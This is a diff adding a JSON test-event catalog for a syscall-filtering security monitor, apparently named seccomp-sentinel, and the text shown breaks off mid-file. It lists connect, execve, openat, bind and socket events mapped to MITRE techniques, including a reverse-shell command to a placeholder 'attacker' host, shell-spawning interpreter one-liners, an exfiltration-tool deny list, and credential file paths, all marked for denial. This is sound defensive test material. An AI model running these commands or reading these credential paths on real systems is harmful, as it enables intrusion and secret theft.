@@ -1,0 +1,1540 @@
+{
+  "$schema": "event-catalog-schema",
+  "version": "1.0.0",
+  "description": "Comprehensive catalog of all testable seccomp-sentinel events across 7 intercepted syscalls",
+  "total_events": 168,
+  "syscalls": {
+    "connect": {
+      "nr_x86_64": 42,
+      "nr_aarch64": 203,
+      "signature": "int connect(int sockfd, const struct sockaddr *addr, socklen_t addrlen)",
+      "requires_mem_read": true,
+      "events": {
+        "ipv4_standard": {
+          "id": "CONN-001",
+          "category": "argument_variation",
+          "description": "IPv4 standard remote connection",
+          "args": { "family": 2, "address": "93.184.216.34", "port": 443 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv4_localhost": {
+          "id": "CONN-002",
+          "category": "argument_variation",
+          "description": "IPv4 localhost — SSRF pivot to local services",
+          "args": { "family": 2, "address": "127.0.0.1", "port": 8080 },
+          "expected_action": "policy_dependent",
+          "threat": "T1090"
+        },
+        "ipv4_non_standard_loopback": {
+          "id": "CONN-003",
+          "category": "argument_variation",
+          "description": "Non-standard loopback 127.0.0.2 — WAF bypass",
+          "args": { "family": 2, "address": "127.0.0.2", "port": 80 },
+          "expected_action": "policy_dependent",
+          "threat": "T1090"
+        },
+        "ipv4_private_10": {
+          "id": "CONN-004",
+          "category": "argument_variation",
+          "description": "Private network 10.0.0.0/8 — internal service access",
+          "args": { "family": 2, "address": "10.0.1.5", "port": 5432 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv4_private_172": {
+          "id": "CONN-005",
+          "category": "argument_variation",
+          "description": "Docker bridge 172.17.0.1 — Docker API access",
+          "args": { "family": 2, "address": "172.17.0.1", "port": 2375 },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "ipv4_private_192": {
+          "id": "CONN-006",
+          "category": "argument_variation",
+          "description": "Local network 192.168.x.x — lateral movement",
+          "args": { "family": 2, "address": "192.168.1.100", "port": 22 },
+          "expected_action": "policy_dependent",
+          "threat": "T1021"
+        },
+        "ipv4_cloud_metadata": {
+          "id": "CONN-007",
+          "category": "security",
+          "severity": "critical",
+          "description": "Cloud metadata SSRF — AWS/GCP/Azure IMDS",
+          "args": { "family": 2, "address": "169.254.169.254", "port": 80 },
+          "expected_action": "deny",
+          "threat": "T1552.005"
+        },
+        "ipv4_broadcast": {
+          "id": "CONN-008",
+          "category": "argument_variation",
+          "description": "Broadcast address — anomalous",
+          "args": { "family": 2, "address": "255.255.255.255", "port": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "ipv4_multicast": {
+          "id": "CONN-009",
+          "category": "argument_variation",
+          "description": "Multicast — discovery/exfiltration",
+          "args": { "family": 2, "address": "224.0.0.1", "port": 5353 },
+          "expected_action": "deny",
+          "threat": "T1048"
+        },
+        "ipv4_unspecified": {
+          "id": "CONN-010",
+          "category": "argument_variation",
+          "description": "Unspecified 0.0.0.0 — OS-dependent behavior",
+          "args": { "family": 2, "address": "0.0.0.0", "port": 80 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "ipv4_port_zero": {
+          "id": "CONN-011",
+          "category": "edge_case",
+          "description": "Port 0 — ephemeral, unusual for connect",
+          "args": { "family": 2, "address": "10.0.0.1", "port": 0 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv4_c2_high_port": {
+          "id": "CONN-012",
+          "category": "security",
+          "severity": "medium",
+          "description": "High port C2 callback",
+          "args": { "family": 2, "address": "198.51.100.1", "port": 4444 },
+          "expected_action": "deny",
+          "threat": "T1071.001"
+        },
+        "ipv4_dangerous_ports": {
+          "id": "CONN-013",
+          "category": "security",
+          "severity": "high",
+          "description": "Well-known service ports (Redis, MySQL, etc.)",
+          "args_variants": [
+            { "address": "10.0.0.1", "port": 6379, "service": "redis" },
+            { "address": "10.0.0.1", "port": 3306, "service": "mysql" },
+            { "address": "10.0.0.1", "port": 5432, "service": "postgres" },
+            { "address": "10.0.0.1", "port": 27017, "service": "mongodb" },
+            { "address": "10.0.0.1", "port": 9200, "service": "elasticsearch" }
+          ],
+          "expected_action": "policy_dependent",
+          "threat": "T1021"
+        },
+        "ipv6_standard": {
+          "id": "CONN-014",
+          "category": "argument_variation",
+          "description": "IPv6 standard remote",
+          "args": { "family": 10, "address": "2607:f8b0:4004:800::200e", "port": 443 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv6_loopback": {
+          "id": "CONN-015",
+          "category": "argument_variation",
+          "description": "IPv6 loopback ::1",
+          "args": { "family": 10, "address": "::1", "port": 8080 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv6_mapped_ipv4_localhost": {
+          "id": "CONN-016",
+          "category": "security",
+          "severity": "critical",
+          "description": "IPv6-mapped IPv4 127.0.0.1 — evades IPv4-only CIDR checks",
+          "args": { "family": 10, "address": "::ffff:127.0.0.1", "port": 80 },
+          "expected_action": "must_normalize_to_ipv4",
+          "threat": "T1090"
+        },
+        "ipv6_mapped_metadata": {
+          "id": "CONN-017",
+          "category": "security",
+          "severity": "critical",
+          "description": "IPv6-mapped cloud metadata — SSRF bypass",
+          "args": { "family": 10, "address": "::ffff:169.254.169.254", "port": 80 },
+          "expected_action": "deny",
+          "threat": "T1552.005"
+        },
+        "ipv6_link_local": {
+          "id": "CONN-018",
+          "category": "argument_variation",
+          "description": "IPv6 link-local — network probing",
+          "args": { "family": 10, "address": "fe80::1", "port": 80, "scope_id": 1 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "unix_docker_sock": {
+          "id": "CONN-019",
+          "category": "security",
+          "severity": "critical",
+          "description": "Docker socket — container escape",
+          "args": { "family": 1, "path": "/var/run/docker.sock" },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "unix_containerd_sock": {
+          "id": "CONN-020",
+          "category": "security",
+          "severity": "critical",
+          "description": "containerd socket — runtime escape",
+          "args": { "family": 1, "path": "/run/containerd/containerd.sock" },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "unix_abstract_namespace": {
+          "id": "CONN-021",
+          "category": "argument_variation",
+          "description": "Abstract Unix socket — covert channel",
+          "args": { "family": 1, "path": "@/tmp/.hidden", "abstract": true },
+          "expected_action": "deny",
+          "threat": "T1071"
+        },
+        "unix_pathname": {
+          "id": "CONN-022",
+          "category": "argument_variation",
+          "description": "Standard Unix pathname socket",
+          "args": { "family": 1, "path": "/tmp/app.sock" },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "unknown_af_netlink": {
+          "id": "CONN-023",
+          "category": "argument_variation",
+          "description": "AF_NETLINK — anomalous in application",
+          "args": { "family": 16 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_addr_pointer": {
+          "id": "CONN-024",
+          "category": "edge_case",
+          "description": "NULL addr pointer (0x0) — must not crash",
+          "args": { "addr_ptr": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "truncated_sockaddr": {
+          "id": "CONN-025",
+          "category": "edge_case",
+          "description": "Truncated sockaddr (addrlen < sizeof)",
+          "args": { "addrlen": 2 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "oversized_addrlen": {
+          "id": "CONN-026",
+          "category": "edge_case",
+          "description": "Oversized addrlen (65535)",
+          "args": { "addrlen": 65535 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "unmapped_addr": {
+          "id": "CONN-027",
+          "category": "edge_case",
+          "description": "Unmapped addr pointer — mem read fails with EIO",
+          "args": { "addr_ptr": "0xDEADBEEF" },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "toctou_process_exit": {
+          "id": "CONN-028",
+          "category": "edge_case",
+          "description": "Process exits during mem read — TOCTOU",
+          "args": {},
+          "expected_action": "detect_via_notif_id_valid",
+          "threat": null
+        },
+        "addrlen_zero": {
+          "id": "CONN-029",
+          "category": "edge_case",
+          "description": "addrlen = 0 — cannot read family bytes",
+          "args": { "addrlen": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "ipv4_mapped_dual_stack": {
+          "id": "CONN-030",
+          "category": "edge_case",
+          "description": "IPv4-mapped in IPv6 must normalize before rule matching",
+          "args": { "family": 10, "address": "::ffff:10.0.0.5", "port": 3000 },
+          "expected_action": "normalize_then_match",
+          "threat": null
+        }
+      }
+    },
+    "execve": {
+      "nr_x86_64": 59,
+      "nr_aarch64": 221,
+      "signature": "int execve(const char *pathname, char *const argv[], char *const envp[])",
+      "requires_mem_read": true,
+      "events": {
+        "absolute_path": {
+          "id": "EXEC-001",
+          "category": "argument_variation",
+          "description": "Absolute path binary execution",
+          "args": { "pathname": "/usr/bin/ls", "argv": ["ls", "-la"] },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "relative_path": {
+          "id": "EXEC-002",
+          "category": "argument_variation",
+          "description": "Relative path — CWD-dependent",
+          "args": { "pathname": "./payload", "argv": ["./payload"] },
+          "expected_action": "deny",
+          "threat": "T1059"
+        },
+        "path_traversal": {
+          "id": "EXEC-003",
+          "category": "security",
+          "severity": "high",
+          "description": "Path traversal to escape allowed directory",
+          "args": { "pathname": "/app/../../../bin/sh", "argv": ["sh"] },
+          "expected_action": "deny",
+          "threat": "T1059"
+        },
+        "shell_sh": {
+          "id": "EXEC-004",
+          "category": "security",
+          "severity": "high",
+          "description": "Shell execution — /bin/sh",
+          "args": { "pathname": "/bin/sh", "argv": ["sh"] },
+          "expected_action": "deny",
+          "threat": "T1059.004"
+        },
+        "shell_bash": {
+          "id": "EXEC-005",
+          "category": "security",
+          "severity": "high",
+          "description": "Shell execution — /bin/bash",
+          "args": { "pathname": "/bin/bash", "argv": ["bash"] },
+          "expected_action": "deny",
+          "threat": "T1059.004"
+        },
+        "shell_variants": {
+          "id": "EXEC-006",
+          "category": "security",
+          "severity": "high",
+          "description": "Other shell variants",
+          "args_variants": [
+            { "pathname": "/bin/dash" },
+            { "pathname": "/bin/zsh" },
+            { "pathname": "/bin/csh" },
+            { "pathname": "/bin/fish" },
+            { "pathname": "/bin/busybox", "argv": ["sh"] }
+          ],
+          "expected_action": "deny",
+          "threat": "T1059.004"
+        },
+        "interpreter_python": {
+          "id": "EXEC-007",
+          "category": "security",
+          "severity": "high",
+          "description": "Python interpreter — can exec shell",
+          "args": { "pathname": "/usr/bin/python3", "argv": ["python3", "-c", "import os; os.system('sh')"] },
+          "expected_action": "deny",
+          "threat": "T1059.006"
+        },
+        "interpreter_node": {
+          "id": "EXEC-008",
+          "category": "security",
+          "severity": "high",
+          "description": "Node.js interpreter",
+          "args": { "pathname": "/usr/local/bin/node", "argv": ["node", "-e", "require('child_process').execSync('sh')"] },
+          "expected_action": "deny",
+          "threat": "T1059.007"
+        },
+        "interpreter_perl_ruby": {
+          "id": "EXEC-009",
+          "category": "security",
+          "severity": "high",
+          "description": "Perl/Ruby interpreters",
+          "args_variants": [
+            { "pathname": "/usr/bin/perl", "argv": ["perl", "-e", "exec '/bin/sh'"] },
+            { "pathname": "/usr/bin/ruby", "argv": ["ruby", "-e", "exec('/bin/sh')"] }
+          ],
+          "expected_action": "deny",
+          "threat": "T1059"
+        },
+        "network_tools": {
+          "id": "EXEC-010",
+          "category": "security",
+          "severity": "high",
+          "description": "Network reconnaissance and exfiltration tools",
+          "args_variants": [
+            { "pathname": "/usr/bin/curl" },
+            { "pathname": "/usr/bin/wget" },
+            { "pathname": "/usr/bin/nc" },
+            { "pathname": "/usr/bin/nmap" },
+            { "pathname": "/usr/bin/socat" },
+            { "pathname": "/usr/bin/ssh" },
+            { "pathname": "/usr/bin/scp" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1046"
+        },
+        "recon_tools": {
+          "id": "EXEC-011",
+          "category": "security",
+          "severity": "medium",
+          "description": "System information discovery",
+          "args_variants": [
+            { "pathname": "/usr/bin/whoami" },
+            { "pathname": "/usr/bin/id" },
+            { "pathname": "/usr/bin/uname" },
+            { "pathname": "/usr/bin/hostname" },
+            { "pathname": "/usr/bin/env" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1082"
+        },
+        "package_managers": {
+          "id": "EXEC-012",
+          "category": "security",
+          "severity": "high",
+          "description": "Package management in container",
+          "args_variants": [
+            { "pathname": "/usr/bin/apt" },
+            { "pathname": "/usr/bin/apt-get" },
+            { "pathname": "/usr/bin/yum" },
+            { "pathname": "/usr/bin/pip" },
+            { "pathname": "/usr/bin/npm" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1072"
+        },
+        "compilers": {
+          "id": "EXEC-013",
+          "category": "security",
+          "severity": "high",
+          "description": "Compilers — building exploits at runtime",
+          "args_variants": [
+            { "pathname": "/usr/bin/gcc" },
+            { "pathname": "/usr/bin/make" },
+            { "pathname": "/usr/bin/as" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1027.004"
+        },
+        "container_escape_tools": {
+          "id": "EXEC-014",
+          "category": "security",
+          "severity": "critical",
+          "description": "Namespace escape tools",
+          "args_variants": [
+            { "pathname": "/usr/bin/nsenter" },
+            { "pathname": "/usr/bin/unshare" },
+            { "pathname": "/usr/sbin/chroot" },
+            { "pathname": "/usr/sbin/pivot_root" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "fileless_execution": {
+          "id": "EXEC-015",
+          "category": "security",
+          "severity": "critical",
+          "description": "Fileless execution via memfd/procfd",
+          "args_variants": [
+            { "pathname": "/proc/self/fd/3" },
+            { "pathname": "/dev/fd/3" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1620"
+        },
+        "tmp_execution": {
+          "id": "EXEC-016",
+          "category": "security",
+          "severity": "high",
+          "description": "Execution from world-writable directories",
+          "args_variants": [
+            { "pathname": "/tmp/payload" },
+            { "pathname": "/dev/shm/exploit" },
+            { "pathname": "/var/tmp/malware" },
+            { "pathname": "/tmp/.hidden_payload" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1059"
+        },
+        "argv0_spoofing": {
+          "id": "EXEC-017",
+          "category": "security",
+          "severity": "medium",
+          "description": "argv[0] spoofing — process name masquerading",
+          "args": { "pathname": "/bin/sh", "argv": ["httpd"] },
+          "expected_action": "deny",
+          "threat": "T1036.005"
+        },
+        "allowed_runtime_bun": {
+          "id": "EXEC-018",
+          "category": "argument_variation",
+          "description": "Expected Bun runtime — should be allowed",
+          "args": { "pathname": "/usr/local/bin/bun", "argv": ["bun", "run", "/app/index.ts"] },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "reverse_shell": {
+          "id": "EXEC-019",
+          "category": "security",
+          "severity": "critical",
+          "description": "Reverse shell via bash -i",
+          "args": { "pathname": "/bin/sh", "argv": ["sh", "-c", "bash -i >& /dev/tcp/attacker/4444 0>&1"] },
+          "expected_action": "deny",
+          "threat": "T1059.004"
+        },
+        "credential_tools": {
+          "id": "EXEC-020",
+          "category": "security",
+          "severity": "high",
+          "description": "Credential manipulation tools",
+          "args_variants": [
+            { "pathname": "/usr/bin/passwd" },
+            { "pathname": "/usr/sbin/useradd" },
+            { "pathname": "/usr/bin/sudo" },
+            { "pathname": "/usr/bin/su" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1548.001"
+        },
+        "null_pathname": {
+          "id": "EXEC-021",
+          "category": "edge_case",
+          "description": "NULL pathname — kernel EFAULT",
+          "args": { "pathname_ptr": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "empty_pathname": {
+          "id": "EXEC-022",
+          "category": "edge_case",
+          "description": "Empty pathname string",
+          "args": { "pathname": "" },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "path_max_exceeded": {
+          "id": "EXEC-023",
+          "category": "edge_case",
+          "description": "Pathname > 4096 bytes — truncate safely",
+          "args": { "pathname_length": 5000 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_argv": {
+          "id": "EXEC-024",
+          "category": "edge_case",
+          "description": "NULL argv — legal on Linux",
+          "args": { "pathname": "/bin/ls", "argv": null },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "large_argc": {
+          "id": "EXEC-025",
+          "category": "edge_case",
+          "description": "Hundreds of argv entries — cap at 32",
+          "args": { "pathname": "/bin/echo", "argc": 500 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "non_utf8_pathname": {
+          "id": "EXEC-026",
+          "category": "edge_case",
+          "description": "Non-UTF8 bytes in pathname — lossy conversion",
+          "args": { "pathname_bytes": [47, 116, 109, 112, 47, 255, 254] },
+          "expected_action": "deny",
+          "threat": null
+        }
+      }
+    },
+    "openat": {
+      "nr_x86_64": 257,
+      "nr_aarch64": 56,
+      "signature": "int openat(int dirfd, const char *pathname, int flags, mode_t mode)",
+      "requires_mem_read": true,
+      "events": {
+        "absolute_at_fdcwd": {
+          "id": "OPEN-001",
+          "category": "argument_variation",
+          "description": "Absolute path with AT_FDCWD",
+          "args": { "dirfd": -100, "pathname": "/app/config.json", "flags": 0 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "relative_at_fdcwd": {
+          "id": "OPEN-002",
+          "category": "argument_variation",
+          "description": "Relative to CWD",
+          "args": { "dirfd": -100, "pathname": "config.json", "flags": 0 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "relative_to_dirfd": {
+          "id": "OPEN-003",
+          "category": "argument_variation",
+          "description": "Relative to explicit dirfd — requires /proc/pid/fd/N resolution",
+          "args": { "dirfd": 5, "pathname": "secret.key", "flags": 0 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "path_traversal": {
+          "id": "OPEN-004",
+          "category": "security",
+          "severity": "high",
+          "description": "Path traversal ../../../etc/shadow",
+          "args": { "dirfd": -100, "pathname": "../../../etc/shadow", "flags": 0 },
+          "expected_action": "deny",
+          "threat": "T1083"
+        },
+        "etc_shadow": {
+          "id": "OPEN-005",
+          "category": "security",
+          "severity": "critical",
+          "description": "Password hash file",
+          "args": { "dirfd": -100, "pathname": "/etc/shadow", "flags": 0 },
+          "expected_action": "deny",
+          "threat": "T1552.001"
+        },
+        "ssh_keys": {
+          "id": "OPEN-006",
+          "category": "security",
+          "severity": "critical",
+          "description": "SSH private keys",
+          "args_variants": [
+            { "pathname": "/root/.ssh/id_rsa" },
+            { "pathname": "/root/.ssh/id_ed25519" },
+            { "pathname": "/home/user/.ssh/authorized_keys" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1552.004"
+        },
+        "cloud_credentials": {
+          "id": "OPEN-007",
+          "category": "security",
+          "severity": "critical",
+          "description": "Cloud provider credentials",
+          "args_variants": [
+            { "pathname": "/root/.aws/credentials" },
+            { "pathname": "/root/.config/gcloud/application_default_credentials.json" },
+            { "pathname": "/root/.azure/accessTokens.json" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1552.001"
+        },
+        "k8s_service_account": {
+          "id": "OPEN-008",
+          "category": "security",
+          "severity": "critical",
+          "description": "Kubernetes service account token",
+          "args": { "pathname": "/var/run/secrets/kubernetes.io/serviceaccount/token" },
+          "expected_action": "deny",
+          "threat": "T1552.001"
+        },
+        "proc_environ": {
+          "id": "OPEN-009",
+          "category": "security",
+          "severity": "high",
+          "description": "Process environment — secret extraction",
+          "args_variants": [
+            { "pathname": "/proc/self/environ" },
+            { "pathname": "/proc/1/environ" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1552"
+        },
+        "proc_maps": {
+          "id": "OPEN-010",
+          "category": "security",
+          "severity": "medium",
+          "description": "Process memory maps — ASLR bypass",
+          "args": { "pathname": "/proc/self/maps" },
+          "expected_action": "deny",
+          "threat": "T1057"
+        },
+        "docker_sock": {
+          "id": "OPEN-011",
+          "category": "security",
+          "severity": "critical",
+          "description": "Docker socket via openat",
+          "args": { "pathname": "/var/run/docker.sock", "flags": 2 },
+          "expected_action": "deny",
+          "threat": "T1611"
+        },
+        "cron_persistence": {
+          "id": "OPEN-012",
+          "category": "security",
+          "severity": "high",
+          "description": "Cron job persistence",
+          "args_variants": [
+            { "pathname": "/etc/crontab", "flags": 1 },
+            { "pathname": "/etc/cron.d/backdoor", "flags": 65 },
+            { "pathname": "/var/spool/cron/root", "flags": 1 }
+          ],
+          "expected_action": "deny",
+          "threat": "T1053.003"
+        },
+        "ld_preload_injection": {
+          "id": "OPEN-013",
+          "category": "security",
+          "severity": "critical",
+          "description": "Shared library injection via ld.so.preload",
+          "args_variants": [
+            { "pathname": "/etc/ld.so.preload", "flags": 65 },
+            { "pathname": "/etc/ld.so.conf", "flags": 65 }
+          ],
+          "expected_action": "deny",
+          "threat": "T1574.006"
+        },
+        "dev_mem": {
+          "id": "OPEN-014",
+          "category": "security",
+          "severity": "critical",
+          "description": "Direct memory/port access",
+          "args_variants": [
+            { "pathname": "/dev/mem" },
+            { "pathname": "/dev/kmem" },
+            { "pathname": "/dev/port" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1006"
+        },
+        "raw_disk": {
+          "id": "OPEN-015",
+          "category": "security",
+          "severity": "critical",
+          "description": "Raw disk device access",
+          "args_variants": [
+            { "pathname": "/dev/sda" },
+            { "pathname": "/dev/vda1" }
+          ],
+          "expected_action": "deny",
+          "threat": "T1006"
+        },
+        "write_to_app": {
+          "id": "OPEN-016",
+          "category": "argument_variation",
+          "description": "Write to app directory — expected behavior",
+          "args": { "pathname": "/app/data/output.json", "flags": 65 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "read_app_source": {
+          "id": "OPEN-017",
+          "category": "argument_variation",
+          "description": "Read app source — expected behavior",
+          "args": { "pathname": "/app/index.ts", "flags": 0 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "shell_rc_persistence": {
+          "id": "OPEN-018",
+          "category": "security",
+          "severity": "high",
+          "description": "Shell RC file persistence",
+          "args_variants": [
+            { "pathname": "/root/.bashrc", "flags": 1 },
+            { "pathname": "/root/.profile", "flags": 1 }
+          ],
+          "expected_action": "deny",
+          "threat": "T1546.004"
+        },
+        "resolv_conf": {
+          "id": "OPEN-019",
+          "category": "security",
+          "severity": "high",
+          "description": "DNS configuration tampering",
+          "args": { "pathname": "/etc/resolv.conf", "flags": 1 },
+          "expected_action": "deny",
+          "threat": "T1557"
+        },
+        "at_empty_path": {
+          "id": "OPEN-020",
+          "category": "edge_case",
+          "description": "AT_EMPTY_PATH with empty string — operates on dirfd",
+          "args": { "dirfd": 5, "pathname": "", "flags": 4096 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "null_pathname": {
+          "id": "OPEN-021",
+          "category": "edge_case",
+          "description": "NULL pathname pointer",
+          "args": { "pathname_ptr": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "path_max_exceeded": {
+          "id": "OPEN-022",
+          "category": "edge_case",
+          "description": "Pathname > 4096 bytes",
+          "args": { "pathname_length": 5000 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "symlink_race": {
+          "id": "OPEN-023",
+          "category": "edge_case",
+          "description": "Symlink target changes between read and execution",
+          "args": { "pathname": "/tmp/symlink_to_shadow" },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "dirfd_resolution_fail": {
+          "id": "OPEN-024",
+          "category": "edge_case",
+          "description": "dirfd readlink fails — process exited",
+          "args": { "dirfd": 999, "pathname": "file.txt" },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "non_utf8_pathname": {
+          "id": "OPEN-025",
+          "category": "edge_case",
+          "description": "Non-UTF8 bytes in pathname",
+          "args": { "pathname_bytes": [47, 116, 109, 112, 47, 255] },
+          "expected_action": "deny",
+          "threat": null
+        }
+      }
+    },
+    "bind": {
+      "nr_x86_64": 49,
+      "nr_aarch64": 200,
+      "signature": "int bind(int sockfd, const struct sockaddr *addr, socklen_t addrlen)",
+      "requires_mem_read": true,
+      "events": {
+        "ipv4_wildcard_app_port": {
+          "id": "BIND-001",
+          "category": "argument_variation",
+          "description": "Expected app port on all interfaces",
+          "args": { "family": 2, "address": "0.0.0.0", "port": 3000 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "ipv4_localhost_app_port": {
+          "id": "BIND-002",
+          "category": "argument_variation",
+          "description": "App port on localhost only",
+          "args": { "family": 2, "address": "127.0.0.1", "port": 3000 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "ipv4_ephemeral_port": {
+          "id": "BIND-003",
+          "category": "argument_variation",
+          "description": "Port 0 — kernel assigns ephemeral",
+          "args": { "family": 2, "address": "0.0.0.0", "port": 0 },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "ipv4_privileged_port": {
+          "id": "BIND-004",
+          "category": "security",
+          "severity": "medium",
+          "description": "Privileged port < 1024",
+          "args_variants": [
+            { "address": "0.0.0.0", "port": 80 },
+            { "address": "0.0.0.0", "port": 443 }
+          ],
+          "expected_action": "deny",
+          "threat": null
+        },
+        "ipv4_backdoor_ports": {
+          "id": "BIND-005",
+          "category": "security",
+          "severity": "high",
+          "description": "Common reverse shell / backdoor ports",
+          "args_variants": [
+            { "port": 4444 },
+            { "port": 4443 },
+            { "port": 8443 },
+            { "port": 9999 }
+          ],
+          "expected_action": "deny",
+          "threat": "T1571"
+        },
+        "ipv4_sentinel_health_port": {
+          "id": "BIND-006",
+          "category": "security",
+          "severity": "high",
+          "description": "Sentinel health check port — reserved",
+          "args": { "family": 2, "address": "0.0.0.0", "port": 19999 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "ipv6_wildcard": {
+          "id": "BIND-007",
+          "category": "argument_variation",
+          "description": "IPv6 wildcard — also accepts IPv4 on dual-stack",
+          "args": { "family": 10, "address": "::", "port": 3000 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "unix_pathname": {
+          "id": "BIND-008",
+          "category": "argument_variation",
+          "description": "Unix pathname socket bind",
+          "args": { "family": 1, "path": "/var/run/app.sock" },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "unix_abstract": {
+          "id": "BIND-009",
+          "category": "argument_variation",
+          "description": "Abstract Unix socket bind — no filesystem permissions",
+          "args": { "family": 1, "path": "@app-internal", "abstract": true },
+          "expected_action": "policy_dependent",
+          "threat": null
+        },
+        "af_packet": {
+          "id": "BIND-010",
+          "category": "security",
+          "severity": "critical",
+          "description": "AF_PACKET bind — raw packet capture",
+          "args": { "family": 17 },
+          "expected_action": "deny",
+          "threat": "T1040"
+        },
+        "af_netlink": {
+          "id": "BIND-011",
+          "category": "security",
+          "severity": "high",
+          "description": "AF_NETLINK bind — kernel networking state",
+          "args": { "family": 16 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "null_addr": {
+          "id": "BIND-012",
+          "category": "edge_case",
+          "description": "NULL addr pointer",
+          "args": { "addr_ptr": 0 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "truncated_sockaddr": {
+          "id": "BIND-013",
+          "category": "edge_case",
+          "description": "Truncated sockaddr",
+          "args": { "addrlen": 2 },
+          "expected_action": "deny",
+          "threat": null
+        },
+        "port_dns_hijack": {
+          "id": "BIND-014",
+          "category": "security",
+          "severity": "high",
+          "description": "DNS port bind — local DNS hijack",
+          "args": { "family": 2, "address": "0.0.0.0", "port": 53 },
+          "expected_action": "deny",
+          "threat": "T1557"
+        }
+      }
+    },
+    "socket": {
+      "nr_x86_64": 41,
+      "nr_aarch64": 198,
+      "signature": "int socket(int domain, int type, int protocol)",
+      "requires_mem_read": false,
+      "events": {
+        "tcp_ipv4": {
+          "id": "SOCK-001",
+          "category": "argument_variation",
+          "description": "Standard TCP IPv4",
+          "args": { "domain": 2, "type": 1, "protocol": 6 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "udp_ipv4": {
+          "id": "SOCK-002",
+          "category": "argument_variation",
+          "description": "Standard UDP IPv4",
+          "args": { "domain": 2, "type": 2, "protocol": 17 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "tcp_ipv6": {
+          "id": "SOCK-003",
+          "category": "argument_variation",
+          "description": "Standard TCP IPv6",
+          "args": { "domain": 10, "type": 1, "protocol": 6 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "unix_stream": {
+          "id": "SOCK-004",
+          "category": "argument_variation",
+          "description": "Unix domain stream socket",
+          "args": { "domain": 1, "type": 1, "protocol": 0 },
+          "expected_action": "allow",
+          "threat": null
+        },
+        "raw_icmp": {
+          "id": "SOCK-005",
+          "category": "security",
+          "severity": "high",
+          "description": "Raw ICMP — ping sweep, ICMP tunneling",
+          "args": { "domain": 2, "type": 3, "protocol": 1 },
+          "expected_action": "deny",
+          "threat": "T1048"
+        },
+        "raw_arbitrary": {
+          "id": "SOCK-006",
+          "category": "security",
+          "severity": "critical",
+          "description": "Raw socket arbitrary protocol — packet crafting",
+          "args": { "domain": 2, "type": 3, "protocol": 255 },
+          "expected_action": "deny",
+          "threat": "T1095"
+        },
+        "packet_raw": {
+          "id": "SOCK-007",
+          "category": "security",
+          "severity": "critical",
+          "description": "AF_PACKET raw — full link-layer capture, ARP spoofing",
+          "args": { "domain": 17, "type": 3, "protocol": 3 },
+          "expected_action": "deny",
+          "threat": "T1040"
+        },
+        "packet_arp": {
+          "id": "SOCK-008",
+          "category": "security",
+          "severity": "critical",
+          "description": "AF_PACKET ARP — ARP spoofing",
+          "args": { "domain": 17, "type": 2, "protocol": 2054 },
+          "expected_action": "deny",
+          "threat": "T1557.002"
+        },
+        "netlink_route": {
+          "id": "SOCK-009",
+          "category": "security",
+          "severity": "high",
+          "description": "AF_NETLINK route — routing table modification",
+          "args": { "domain": 16, "type": 3, "protocol": 0 },
+          "expected_action": "deny",
+          "threat": "T1557"
+        },
+        "netlink_audit": {
+          "id": "SOCK-010",
+          "category": "security",
+          "severity": "critical",
+          "description": "AF_NETLINK audit — can disable audit logging",
+          "args": { "domain": 16, "type": 3, "protocol": 9 },
+          "expected_action": "deny",
+          "threat": "T1562.002"
+        },
+        "bluetooth": {
+          "id": "SOCK-011",
+          "category": "argument_variation",
+          "description": "AF_BLUETOOTH — anomalous in server context",
